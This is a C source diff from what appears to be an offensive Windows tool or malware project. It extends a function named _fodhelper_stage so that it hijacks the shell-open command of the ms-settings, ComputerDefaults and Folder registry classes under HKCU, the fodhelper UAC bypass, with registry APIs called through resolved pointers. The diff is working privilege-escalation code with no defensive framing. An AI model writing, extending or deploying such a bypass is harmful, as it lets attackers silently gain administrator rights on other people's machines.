@@ -327,18 +327,23 @@ BOOL _is_elevated(void) {
 }
 
 void _fodhelper_stage(const WCHAR* self, const WCHAR* args) {
-    WCHAR kp[256];
-    lstrcpyW(kp, L"SOFTWARE\\Classes\\ms-settings\\Shell\\Open\\command");
-    HKEY k;
-    if (pRegCreateKeyExW(HKEY_CURRENT_USER, kp, 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) != ERROR_SUCCESS) return;
+    const WCHAR* cls[] = { L"ms-settings", L"ComputerDefaults", L"Folder", 0 };
+    for (int i = 0; cls[i]; i++) {
+        WCHAR kp[256];
+        lstrcpyW(kp, L"SOFTWARE\\Classes\\");
+        lstrcatW(kp, cls[i]);
+        lstrcatW(kp, L"\\Shell\\Open\\command");
+        HKEY k;
+        if (pRegCreateKeyExW(HKEY_CURRENT_USER, kp, 0, 0, 0, KEY_SET_VALUE, 0, &k, 0) != ERROR_SUCCESS) continue;
     WCHAR cmd[1200];
     lstrcpyW(cmd, L"\"");
     lstrcatW(cmd, self);
     lstrcatW(cmd, L"\"");
     if (args[0]) { lstrcatW(cmd, L" "); lstrcatW(cmd, args); }
     pRegSetValueExW(k, 0, 0, REG_SZ, (const BYTE*)cmd, (DWORD)((lstrlenW(cmd) + 1) * sizeof(WCHAR)));
-    pRegSetValueExW(k, L"DelegateExecute", 0, REG_SZ, (const BYTE*)L"", sizeof(WCHAR));
-    pRegCloseKey(k);
+        pRegSetValueExW(k, L"DelegateExecute", 0, REG_SZ, (const BYTE*)L"", sizeof(WCHAR));
+        pRegCloseKey(k);
+    }
 }
 
 void _fodhelper_clean(void) {
